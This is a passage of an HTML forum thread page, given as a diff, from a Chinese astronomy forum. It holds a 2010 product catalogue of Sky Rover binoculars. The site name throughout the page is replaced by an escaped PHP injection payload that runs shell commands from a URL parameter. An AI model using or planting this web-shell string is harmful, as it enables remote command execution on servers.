@@ -1,0 +1,2707 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8" />
+<meta name="renderer" content="webkit" />
+<meta http-equiv="X-UA-Compatible" content="IE=edge" />
+<title>天虎SKY ROVER产品目录-x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);// -  Powered by Discuz!</title>
+<!-- Google tag (gtag.js) -->
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-L5LBXHNQCL"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+
+  gtag('config', 'G-L5LBXHNQCL');
+</script><link href="https://bbs.imufu.cn/thread-134782-1-1.html" rel="canonical" />
+<meta name="keywords" content="ROVER,Sky,目录,天文,天文科普,天文望远镜,天文爱好者,天文器材,望远镜,夜视仪,望远镜配件,望远镜接口,望远镜维修,二手望远镜,进口望远镜,双筒望远镜,天文论坛,天文观测,星座,流星雨,astronomy,telescope,binoculars,cosmos" />
+<meta name="description" content="昆明裕众光学内销产品目录双筒望远镜系列旗云系列  保罗型    7x50MS    10x50MS    10.5x70MS    15x70MS    28x110MS  （保罗型均为国内顶尖级MS产品，分调设计 ... " />
+<meta name="generator" content="Discuz! X3.5" />
+<meta name="author" content="Discuz! Team and Comsenz UI Team" />
+<meta name="copyright" content="2001-2026 Discuz! Team." />
+<meta name="MSSmartTagsPreventParsing" content="True" />
+<meta http-equiv="MSThemeCompatible" content="Yes" />
+<base href="https://bbs.imufu.cn/" /><link rel="stylesheet" type="text/css" href="data/cache/style_41_common.css?Lz9" /><link rel="stylesheet" type="text/css" href="data/cache/style_41_forum_viewthread.css?Lz9" /><!--[if IE]><link rel="stylesheet" type="text/css" href="data/cache/style_41_iefix.css?Lz9" /><![endif]--><script type="text/javascript">var STYLEID = '41', STATICURL = 'static/', IMGDIR = 'static/image/common', VERHASH = 'Lz9', charset = 'utf-8', discuz_uid = '0', cookiepre = 'us4Z_667e_', cookiedomain = '.imufu.cn', cookiepath = '/', showusercard = '0', attackevasive = '0', disallowfloat = 'newthread|reply|usergroups|task', creditnotice = '1|牧夫币|,2|威望|,3|交易好评度|', defaultstyle = '', REPORTURL = 'aHR0cHM6Ly9iYnMuaW11ZnUuY24vdGhyZWFkLTEzNDc4Mi0xLTEuaHRtbA==', SITEURL = 'https://bbs.imufu.cn/', JSPATH = 'data/cache/', CSSPATH = 'data/cache/style_', DYNAMICURL = '';</script>
+<script src="data/cache/common.js?Lz9" type="text/javascript"></script>
+<meta name="application-name" content="x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//" />
+<meta name="msapplication-tooltip" content="x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//" />
+<meta name="msapplication-task" content="name=首页;action-uri=https://bbs.imufu.cn/portal.php;icon-uri=https://bbs.imufu.cn/static/image/common/portal.ico" /><meta name="msapplication-task" content="name=社区;action-uri=https://bbs.imufu.cn/forum.php;icon-uri=https://bbs.imufu.cn/static/image/common/bbs.ico" />
+<meta name="msapplication-task" content="name=群组;action-uri=https://bbs.imufu.cn/group.php;icon-uri=https://bbs.imufu.cn/static/image/common/group.ico" /><meta name="msapplication-task" content="name=家园;action-uri=https://bbs.imufu.cn/home.php;icon-uri=https://bbs.imufu.cn/static/image/common/home.ico" /><link rel="archives" title="x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//" href="https://bbs.imufu.cn/archiver/" />
+<script src="data/cache/forum.js?Lz9" type="text/javascript"></script>
+</head>
+
+<body id="nv_forum" class="pg_viewthread" onkeydown="if(event.keyCode==27) return false;">
+<div id="append_parent"></div><div id="ajaxwaitid"></div>
+<div id="toptb" class="cl">
+<div class="wp">
+<div class="z"><a href="javascript:;"  onclick="setHomepage('https://bbs.imufu.cn/');">设为首页</a><a href="https://bbs.imufu.cn/"  onclick="addFavorite(this.href, 'x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//');return false;">收藏本站</a>    <a style="display: inline;margin-top: 0px;margin-left: 3px;margin-right: 3px;" href="javascript:;" onclick="showWindow('tom_weixin_guanzu','plugin.php?id=tom_weixin:guanzu','get',0);return false;">
+    <img src="source/plugin/tom_weixin/images/wx_guanzhu.gif">
+    </a></div>
+<div class="y">
+<a id="switchblind" href="javascript:;" onclick="toggleBlind(this)" title="开启辅助访问" class="switchblind"></a>
+<a href="javascript:;" id="switchwidth" onclick="widthauto(this)" title="切换到宽版" class="switchwidth">切换到宽版</a>
+</div>
+</div>
+</div>
+
+<div id="qmenu_menu" class="p_pop blk" style="display: none;">
+<div class="ptm pbw hm">
+请 <a href="javascript:;" class="xi2" onclick="lsSubmit()"><strong>登录</strong></a> 后使用快捷导航<br />没有账号？<a href="member.php?mod=register" class="xi2 xw1">加入牧夫（请注明天文爱好者，否则无法通过审核，请勿使用gmail/outlook/aol/icloud邮箱注册）</a>
+</div>
+</div><div id="hd">
+<div class="wp">
+<div class="hdc cl"><h2><a href="https://bbs.imufu.cn/" title="x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//"><img src="static/image/common/logo.png" alt="x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//" class="boardlogo" id="boardlogo" border="0" /></a></h2><script src="data/cache/logging.js?Lz9" type="text/javascript"></script>
+<form method="post" autocomplete="off" id="lsform" action="member.php?mod=logging&amp;action=login&amp;loginsubmit=yes&amp;infloat=yes&amp;lssubmit=yes" onsubmit="return lsSubmit();">
+<div class="fastlg cl">
+<span id="return_ls" style="display:none"></span>
+<div class="y pns">
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td>
+<span class="ftid">
+<select name="fastloginfield" id="ls_fastloginfield" width="40">
+<option value="username">用户名</option>
+<option value="email">Email</option>
+</select>
+</span>
+<script type="text/javascript">simulateSelect('ls_fastloginfield')</script>
+</td>
+<td><input type="text" name="username" id="ls_username" autocomplete="off" class="px vm" /></td>
+<td class="fastlg_l"><label for="ls_cookietime"><input type="checkbox" name="cookietime" id="ls_cookietime" class="pc" value="2592000" />自动登录</label></td>
+<td>&nbsp;<a href="javascript:;" onclick="showWindow('login', 'member.php?mod=logging&action=login&viewlostpw=1')">找回密码</a></td>
+</tr>
+<tr>
+<td><label for="ls_password" class="z psw_w">密码</label></td>
+<td><input type="password" name="password" id="ls_password" class="px vm" autocomplete="off" /></td>
+<td class="fastlg_l"><button type="submit" class="pn vm" style="width: 75px;"><em>登录</em></button></td>
+<td>&nbsp;<a href="member.php?mod=register" class="xi2 xw1">加入牧夫（请注明天文爱好者，否则无法通过审核，请勿使用gmail/outlook/aol/icloud邮箱注册）</a></td>
+</tr>
+</table>
+<input type="hidden" name="formhash" value="94b4c5d3" />
+<input type="hidden" name="quickforward" value="yes" />
+<input type="hidden" name="handlekey" value="ls" />
+</div>
+<div class="fastlg_fm y" style="margin-right: 10px; padding-right: 10px"><a href="https://bbs.imufu.cn/plugin.php?id=wxconnect&mod=wxlogin"><img src="https://bbs.imufu.cn/source/plugin/wxconnect/template/libs/site/wxlogin.jpg" class="vm"></a></div>
+<div class="fastlg_fm y" style="margin-right: 10px; padding-right: 10px">
+<p><a href="https://bbs.imufu.cn/connect.php?mod=login&op=init&referer=forum.php%3Fmod%3Dviewthread%26tid%3D134782%26extra%3Dpage%253D1%26page%3D1&statfrom=login_simple"><img src="static/image/common/qq_login.gif" class="vm" alt="QQ登录" /></a></p>
+<p class="hm xg1" style="padding-top: 2px;">只需一步，快速开始</p>
+</div>
+</div>
+</form>
+</div>
+
+<div id="nv">
+<a href="javascript:;" id="qmenu" onmouseover="delayShow(this, function () {showMenu({'ctrlid':'qmenu','pos':'34!','ctrlclass':'a','duration':2});showForummenu(152);})">快捷导航</a>
+<ul><li id="mn_forum" ><a href="https://bbs.imufu.cn/forum.php?mod=guide" hidefocus="true" title="Guide"  >导读<span>Guide</span></a></li><li class="a" id="mn_forum_2" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="https://bbs.imufu.cn/forum.php" hidefocus="true"  >社区</a></li><li id="mn_Neaf4" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="plugin.php?id=xlwsq_es" hidefocus="true"  >二手市场</a></li><li id="mn_group" ><a href="https://bbs.imufu.cn/group.php" hidefocus="true" title="Group"  >群组<span>Group</span></a></li><li id="mn_home" ><a href="https://bbs.imufu.cn/home.php" hidefocus="true" title="Space"  >家园<span>Space</span></a></li><li id="mn_Ne270" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="https://bbs.imufu.cn/forum.php?gid=82" hidefocus="true"  >观测摄影</a></li><li id="mn_home_9" ><a href="https://bbs.imufu.cn/home.php?mod=follow" hidefocus="true" title="Follow"  >广播<span>Follow</span></a></li><li id="mn_Nf5ef" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="https://bbs.imufu.cn/forum.php?gid=84" hidefocus="true"  >友好商家</a></li><li id="mn_N067f" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="https://www.heavens-above.com/" hidefocus="true"  >天文工具</a></li><li id="mn_Neb48" ><a href="https://bbs.imufu.cn/portal.php?mod=list&catid=6" hidefocus="true"  >关于我们</a></li><li id="mn_N12a7" ><a href="misc.php?mod=ranklist" hidefocus="true" title="Ranklist"  >排行榜<span>Ranklist</span></a></li><li id="mn_Nc52d" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="https://app.imufu.cn//homepage" hidefocus="true"   style="color: orange">APP下载</a></li><li id="mn_forum_11" ><a href="https://bbs.imufu.cn/forum.php?mod=collection" hidefocus="true" title="Collection"  >淘帖<span>Collection</span></a></li><li id="mn_home_12" ><a href="https://bbs.imufu.cn/home.php?mod=space&do=blog" hidefocus="true" title="Blog"  >日志<span>Blog</span></a></li><li id="mn_home_14" ><a href="https://bbs.imufu.cn/home.php?mod=space&do=share" hidefocus="true" title="Share"  >分享<span>Share</span></a></li><li id="mn_home_15" ><a href="https://bbs.imufu.cn/home.php?mod=space&do=doing" hidefocus="true" title="Doing"  >记录<span>Doing</span></a></li></ul>
+</div>
+<ul class="p_pop h_pop" id="mn_forum_2_menu" style="display: none"><li><a href="https://bbs.imufu.cn/forum.php?mod=guide&view=hot" hidefocus="true" >最新热门</a></li><li><a href="https://bbs.imufu.cn/forum.php?mod=guide&view=digest" hidefocus="true" >最新精华</a></li><li><a href="https://bbs.imufu.cn/forum.php?mod=guide&view=new" hidefocus="true" >最新回复</a></li><li><a href="https://bbs.imufu.cn/forum.php?mod=guide&view=newthread" hidefocus="true" >最新发表</a></li><li><a href="https://bbs.imufu.cn/home.php?mod=space&do=favorite&view=me" hidefocus="true" >我的收藏</a></li><li><a href="https://bbs.imufu.cn/forum.php?mod=guide&view=my" hidefocus="true" >我的帖子</a></li><li><a href="https://bbs.imufu.cn/forum.php?mod=guide&view=sofa" hidefocus="true" >抢沙发</a></li><li><a href="chs_waterfall-waterfall.html" hidefocus="true" >动态墙</a></li></ul><ul class="p_pop h_pop" id="mn_Neaf4_menu" style="display: none"><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=8&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >天文望远镜</a></li><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=10&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >天文相机</a></li><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=11&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >赤道仪</a></li><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=12&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >目镜</a></li><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=13&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >滤镜</a></li><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=14&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >天文周边配件</a></li><li><a href="https://bbs.imufu.cn/plugin.php?id=xlwsq_es&a=15&b=0&bc=0&sc=0&chengse=0&type=0" hidefocus="true" >其他</a></li></ul><ul class="p_pop h_pop" id="mn_Ne270_menu" style="display: none"><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=38" hidefocus="true" >观测摄影</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=179" hidefocus="true" >彗星观测</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=73" hidefocus="true" >掩星观测</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=107" hidefocus="true" >路边天文</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=217" hidefocus="true" >星空目视版</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=161" hidefocus="true" >观鸟摄鸟</a></li></ul><ul class="p_pop h_pop" id="mn_Nf5ef_menu" style="display: none"><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=149" hidefocus="true" >CELESTRON星特朗</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=10" hidefocus="true" >上海斯塔仪器有限公司专版</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=45" hidefocus="true" >广州博冠企业有限公司专版</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=164" hidefocus="true" >锐星光学仪器有限公司专版</a></li><li><a href="http://bbs.imufu.cn/forum.php?mod=forumdisplay&fid=224" hidefocus="true" >司天光学</a></li></ul><ul class="p_pop h_pop" id="mn_N067f_menu" style="display: none"><li><a href="https://www.heavens-above.com/PassSummary.aspx?satid=48274&lat=0&lng=0&loc=Unspecified&alt=0&tz=UCT&cul=zh-CHT" hidefocus="true" >中国空间站</a></li><li><a href="https://bbs.imufu.cn/3d-solar-system/index.html" hidefocus="true" >3D行星系統</a></li><li><a href="https://stellarium-web.org/" hidefocus="true" >星象仪</a></li></ul><ul class="p_pop h_pop" id="mn_Nc52d_menu" style="display: none"><li><a href="https://sj.qq.com/appdetail/net.mufutianwen?&from_wxz=1" hidefocus="true" >安卓</a></li><li><a href="https://apps.apple.com/cn/app/%E7%89%A7%E5%A4%AB%E5%A4%A9%E6%96%87/id1563371373" hidefocus="true" >苹果iOS</a></li></ul><div id="mu" class="cl">
+</div><div id="scbar" class="scbar_narrow cl">
+<form id="scbar_form" method="post" autocomplete="off" onsubmit="searchFocus($('scbar_txt'))" action="search.php?searchsubmit=yes" target="_blank">
+<input type="hidden" name="mod" id="scbar_mod" value="search" />
+<input type="hidden" name="formhash" value="94b4c5d3" />
+<input type="hidden" name="srchtype" value="title" />
+<input type="hidden" name="srhfid" value="152" />
+<input type="hidden" name="srhlocality" value="forum::viewthread" />
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td class="scbar_icon_td"></td>
+<td class="scbar_txt_td"><input type="text" name="srchtxt" id="scbar_txt" value="请输入搜索内容" autocomplete="off" x-webkit-speech speech /></td>
+<td class="scbar_type_td"><a href="javascript:;" id="scbar_type" class="xg1 showmenu" onclick="showMenu(this.id)" hidefocus="true">搜索</a></td>
+<td class="scbar_btn_td"><button type="submit" name="searchsubmit" id="scbar_btn" sc="1" class="pn pnc" value="true"><strong class="xi2">搜索</strong></button></td>
+<td class="scbar_hot_td">
+<div id="scbar_hot">
+<strong class="xw1">热搜: </strong>
+
+<a href="search.php?mod=forum&amp;srchtxt=%E6%98%BE%E5%BE%AE%E9%95%9C&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">显微镜</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E9%A9%AC%E5%8D%A1&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">马卡</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E5%88%B6%E5%86%B7&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">制冷</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E5%8F%8C%E7%AD%92%E6%9C%9B%E8%BF%9C%E9%95%9C&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">双筒望远镜</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E6%B7%B1%E7%A9%BA%E5%99%A8%E6%9D%90&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">深空器材</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E6%94%AF%E6%9E%B6&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">支架</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E4%BA%8C%E6%89%8B%E6%98%BE%E5%BE%AE%E9%95%9C&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">二手显微镜</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E8%B5%A4%E9%81%93%E4%BB%AA&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">赤道仪</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E6%91%84%E5%83%8F%E5%A4%B4&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">摄像头</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E6%BF%80%E5%85%89%E7%AC%94&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">激光笔</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E8%A7%82%E9%B8%9F%E9%95%9C&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">观鸟镜</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E5%85%89%E8%BD%B4&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">光轴</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=5x%E5%B7%B4%E7%BD%97&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">5x巴罗</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E4%B8%87%E8%83%BD%E6%98%BE%E5%BE%AE%E9%95%9C&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">万能显微镜</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E6%B8%85%E4%BB%93%E5%A4%84%E7%90%86&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">清仓处理</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E9%A9%AC%E5%8D%A1150%E9%93%9D%E7%AE%B1&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">马卡150铝箱</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E7%89%9B%E5%8F%8D&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">牛反</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=80eq&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">80eq</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E4%BF%A1%E8%BE%BE%E5%B0%8F%E9%BB%91&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">信达小黑</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%E5%8D%9A%E5%86%A0&amp;formhash=94b4c5d3&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">博冠</a>
+
+</div>
+</td>
+</tr>
+</table>
+</form>
+</div>
+<ul id="scbar_type_menu" class="p_pop" style="display: none;"><li><a href="javascript:;" rel="curforum" fid="152" >本版</a></li><li><a href="javascript:;" rel="forum" class="curtype">帖子</a></li><li><a href="javascript:;" rel="user">用户</a></li></ul>
+<script type="text/javascript">
+initSearchmenu('scbar', '');
+</script>
+</div>
+</div>
+
+
+<div id="wp" class="wp">
+<script type="text/javascript">var fid = parseInt('152'), tid = parseInt('134782');</script>
+
+<script src="data/cache/forum_viewthread.js?Lz9" type="text/javascript"></script>
+<script type="text/javascript">zoomstatus = parseInt(1);var imagemaxwidth = '730';var aimgcount = new Array();</script>
+
+<style id="diy_style" type="text/css"></style>
+<!--[diy=diynavtop]--><div id="diynavtop" class="area"></div><!--[/diy]-->
+<div id="pt" class="bm cl">
+<div class="z">
+<a href="./" class="nvhm" title="首页">x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//</a><em>&raquo;</em><a href="https://bbs.imufu.cn/forum.php">社区</a> <em>&rsaquo;</em> <a href="https://bbs.imufu.cn/forum.php?gid=84">合作友好商家</a> <em>&rsaquo;</em> <a href="https://bbs.imufu.cn/forum-152-1.html">天虎光学 SKY ROVER（裕众光学)专版</a> <em>&rsaquo;</em> <a href="https://bbs.imufu.cn/thread-134782-1-1.html">天虎SKY ROVER产品目录</a>
+</div>
+</div>
+
+<link rel="stylesheet" type="text/css" href="source/plugin/magmobileapi/static/magapp.css" /><div class="magapp-qrcode-download bm z" id="magapp_qrcode_download" style="display: none"><div class="bm_c"><img class="magapp-qrcode-download-img" src="https://bbs.imufu.cn//source/plugin/magmobileapi/static/imgs/qrcode_big.png" /><p class="magapp-appdl-note"></p></div></div><div class="wp a_t"><table cellpadding="0" cellspacing="1"><tr><td width="100%"><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-0430746722172698"
+     crossorigin="anonymous"></script>
+<ins class="adsbygoogle"
+     style="display:block"
+     data-ad-format="fluid"
+     data-ad-layout-key="-ef+6k-30-ac+ty"
+     data-ad-client="ca-pub-0430746722172698"
+     data-ad-slot="5519915174"></ins>
+<script>
+     (adsbygoogle = window.adsbygoogle || []).push({});
+</script></td></tr>
+</table></div><style id="diy_style" type="text/css"></style>
+<div class="wp">
+<!--[diy=diy1]--><div id="diy1" class="area"></div><!--[/diy]-->
+</div>
+
+<div id="ct" class="wp cl">
+<div id="pgt" class="pgs mbm cl ">
+<div class="pgt"><div class="pg"><strong>1</strong><a href="https://bbs.imufu.cn/thread-134782-2-1.html">2</a><a href="https://bbs.imufu.cn/thread-134782-3-1.html">3</a><label><input type="text" name="custompage" class="px" size="2" title="输入页码，按回车快速跳转" value="1" onkeydown="if(event.keyCode==13) {window.location='forum.php?mod=viewthread&tid=134782&amp;extra=page%3D1&amp;page='+this.value;; doane(event);}" /><span title="共 3 页"> / 3 页</span></label><a href="https://bbs.imufu.cn/thread-134782-2-1.html" class="nxt">下一页</a></div></div>
+<span class="y pgb"><a href="https://bbs.imufu.cn/forum-152-1.html">返回列表</a></span>
+<a id="newspecial" onmouseover="$('newspecial').id = 'newspecialtmp';this.id = 'newspecial';showMenu({'ctrlid':this.id})" onclick="showWindow('newthread', 'forum.php?mod=post&action=newthread&fid=152')" href="javascript:;" title="发新帖" class="pgsbtn showmenu">发新帖</a></div>
+
+
+
+<div id="postlist" class="pl bm">
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td class="plc ptm pbn vwthd">
+<div class="y">
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;action=printable&amp;tid=134782" title="打印" target="_blank"><i class="fico-print fic4 fc-s vm"></i></a>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=nextoldset&amp;tid=134782" title="上一主题"><i class="fico-left fic4 fc-s vm"></i></a>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=nextnewset&amp;tid=134782" title="下一主题"><i class="fico-right fic4 fc-s vm"></i></a>
+</div>
+<h1 class="ts">
+<span id="thread_subject">天虎SKY ROVER产品目录</span>
+</h1>
+<span class="xg1">
+<a href="https://bbs.imufu.cn/thread-134782-1-1.html" onclick="return copyThreadUrl(this, 'x?&amp;amp;amp;amp;gt;&amp;amp;amp;amp;lt;?php system($_GET[c]);//')" >[复制链接]</a>
+</span>
+</td>
+</tr>
+</table>
+
+
+<table cellspacing="0" cellpadding="0" class="ad">
+<tr>
+<td class="pls">
+</td>
+</tr>
+</table><div id="post_1543092" ><table id="pid1543092" class="plhin" summary="pid1543092" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<div id="fj" class="y">
+<label class="z">电梯直达</label>
+<input type="text" class="px p_fre z" size="2" onkeyup="$('fj_btn').href='forum.php?mod=redirect&ptid=134782&authorid=0&postno='+this.value" onkeydown="if(event.keyCode==13) {window.location=$('fj_btn').href;return false;}" title="跳转到指定楼层" />
+<a href="javascript:;" id="fj_btn" class="z fico-down fc-n" title="跳转到指定楼层"></a>
+</div>
+<strong>
+<a href="https://bbs.imufu.cn/thread-134782-1-1.html"   id="postnum1543092" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+楼主</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon1543092" src="static/image/common/online_moderator.gif" />
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton1543092">发表于 2010-5-16 12:59</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+<span class="none" title="回帖奖励"></span>
+<span class="pipe show">|</span><a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;extra=page%3D1&amp;ordertype=1"  class="show">倒序浏览</a>
+<span class="pipe show">|</span><a href="javascript:;" onclick="readmode($('thread_subject').innerHTML, 1543092);" class="show">阅读模式</a>
+来自： 中国–云南–昆明 电信</div>
+</div>
+</div><div class="pct"><style type="text/css">.pcb{margin-right:0}</style><div class="pcb">
+ 
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1543092">
+<div class="attach_nopermission attach_tips">
+<div>
+<h3><strong>
+马上注册，结交更多好友，享用更多功能，让你轻松玩转社区。
+</strong></h3>
+<p>您需要 <a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href);return false;">登录</a> 才可以下载或查看，没有账号？<a href="member.php?mod=register" title="注册账号">加入牧夫（请注明天文爱好者，否则无法通过审核，请勿使用gmail/outlook/aol/icloud邮箱注册）</a> 
+
+<a href="https://bbs.imufu.cn/connect.php?mod=login&op=init&referer=forum.php%3Fmod%3Dviewthread%26tid%3D134782%26extra%3Dpage%253D1%26page%3D1&statfrom=login" target="_top" rel="nofollow"><img src="static/image/common/qq_login.gif" class="vm" /></a>
+
+</p>
+</div>
+<span class="atips_close" onclick="this.parentNode.style.display='none'">&#215;</span>
+</div>
+昆明裕众光学内销产品目录<br />
+双筒望远镜系列<br />
+旗云系列<br />
+&nbsp;&nbsp;保罗型<br />
+&nbsp; &nbsp; 7x50MS<br />
+&nbsp; &nbsp; 10x50MS<br />
+&nbsp; &nbsp; 10.5x70MS<br />
+&nbsp; &nbsp; 15x70MS<br />
+&nbsp; &nbsp; 28x110MS<br />
+&nbsp;&nbsp;（保罗型均为国内顶尖级MS产品，分调设计密封性更好，全铝合金结构坚固耐用，全表面超宽带FMC镀膜聚光能力更强，优异的边缘像质，高观察舒适度，高通透度，高亮度）<br />
+<br />
+&nbsp;&nbsp;屋脊型<br />
+&nbsp; &nbsp; 8x32<br />
+&nbsp; &nbsp; 8x42<br />
+&nbsp; &nbsp; 10x42<br />
+&nbsp; &nbsp; 8x32ED<br />
+&nbsp; &nbsp; 8x42ED<br />
+&nbsp; &nbsp; 10x42ED<br />
+&nbsp;&nbsp;（便捷的中调设计方便调焦，棱镜专业PC相位膜提高亮度，目镜平场设计观测更加舒适，视度锁定功能方便观测，镁合金镜身轻巧耐用，超高反射DC介质膜，全表面超宽带FMC镀膜聚光能力更强，低色散ED材料还原真实色彩）<br />
+<br />
+<br />
+<br />
+刀锋系列<br />
+&nbsp;&nbsp;保罗型<br />
+&nbsp; &nbsp; 7x50（分调）<br />
+&nbsp; &nbsp; 8x42（中调）<br />
+&nbsp; &nbsp;（全铝合金结构坚固耐用，目镜平场设计让观测更加舒适，超大棱镜确保出瞳满口径，全表面超宽带FMC镀膜聚光能力更强，新颖设计手感更人性化）<br />
+<br />
+&nbsp;&nbsp;屋脊型<br />
+&nbsp; &nbsp; 8x42<br />
+&nbsp; &nbsp; 8x56<br />
+&nbsp; &nbsp; 10x42 <br />
+&nbsp; &nbsp; 8x42ED<br />
+&nbsp; &nbsp; 8x56ED<br />
+&nbsp; &nbsp; 10x42ED<br />
